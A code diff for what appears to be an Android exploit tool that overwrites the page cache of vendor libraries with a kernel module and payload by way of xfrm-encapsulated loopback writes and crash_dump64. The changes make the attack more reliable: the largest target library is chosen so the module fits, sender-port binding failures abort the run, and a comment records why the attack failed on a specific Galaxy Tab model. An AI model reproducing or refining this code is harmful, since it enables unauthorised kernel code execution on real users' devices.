@@ -19,8 +19,6 @@
 #include "aes256.h"
 #include "ko_select.h"
 
-#define eos(s) (s + strlen(s))
-
 static const char kCrashDump[] = "/apex/com.android.runtime/bin/crash_dump64";
 static char    *libcxx_ko_target;
 
@@ -72,8 +70,11 @@ static int spawn_crash_dump(off_t offset, int write_fd, int target_fd, const cha
             execl(kCrashDump, "crashdump64", offstr, libcxx_ko_target, NULL);
         _exit(1);
     }
-    int st = 0;
-    TEMP_FAILURE_RETRY(waitpid(pid, &st, 0));
+    int st = -1;
+    if (TEMP_FAILURE_RETRY(waitpid(pid, &st, 0)) < 0) {
+        printf("waitpid failed: %s\n", strerror(errno));
+        return -1;
+    }
     return st;
 }
 
@@ -172,8 +173,13 @@ static int patch_file_cbc(const char *path, const char *payload, size_t len,
         .sin_port   = htons((uint16_t)g_sender_port),
         .sin_addr   = {.s_addr = htonl(INADDR_LOOPBACK)},
     };
-    if (bind(sk_send, (struct sockaddr *)&src, sizeof(src)) < 0)
-        printf("bind port %d failed: %s\n", g_sender_port, strerror(errno));
+    if (bind(sk_send, (struct sockaddr *)&src, sizeof(src)) < 0) {
+        /* the xfrm state matches on this source port; without it every
+         * encapsulated write is dropped and patching fails misleadingly */
+        printf("bind sender port %d failed: %s\n", g_sender_port, strerror(errno));
+        close(sk_send);
+        return -1;
+    }
     struct sockaddr_in dst = {
         .sin_family = AF_INET,
         .sin_port   = htons((uint16_t)g_encap_port),
@@ -487,11 +493,30 @@ static const char *detect_ko_target(void) {
         "/vendor/lib64/libstagefrighthw.so",
         "/vendor/lib64/libstagefright_aidl_bufferpool2.so",
     };
+    /*
+     * Pick the largest existing candidate. The ko is written into the
+     * target file's page cache at offset 0, so the target must be at
+     * least as large as the ko. On the Galaxy Tab S11 (SM-X730),
+     * libbinderdebug.so is only 86 KiB while
+     * libstagefright_aidl_bufferpool2.so is 185 KiB; picking the first
+     * existing file made patch_ko() fail mid-write with
+     * "read_vendor ... got 0 bytes" once the write offset reached EOF
+     * (at 0x151c0 on that device, 8 bytes before EOF).
+     */
+    const char *best = NULL;
+    off_t best_size = -1;
     for (size_t i = 0; i < sizeof(candidates) / sizeof(candidates[0]); i++) {
-        if (access(candidates[i], F_OK) == 0)
-            return candidates[i];
+        struct stat st;
+        if (stat(candidates[i], &st) != 0)
+            continue;
+        if (st.st_size > best_size) {
+            best = candidates[i];
+            best_size = st.st_size;
+        }
     }
-    return candidates[0];
+    if (best)
+        printf("ko_target candidate: %s (%lld bytes)\n", best, (long long)best_size);
+    return best ? best : candidates[0];
 }
 
 static int hex_to_bytes(const char *hex, uint8_t *out, size_t len) {
@@ -529,6 +554,10 @@ static int setup(int argc, char **argv) {
     }
     if (!encap_port || !sender_port || !spi || !have_aes) {
         usage(argv[0]); return 2;
+    }
+    if (encap_port < 1 || encap_port > 65535 || sender_port < 1 || sender_port > 65535) {
+        fprintf(stderr, "invalid port number\n");
+        return 2;
     }
 
     g_encap_port  = encap_port;
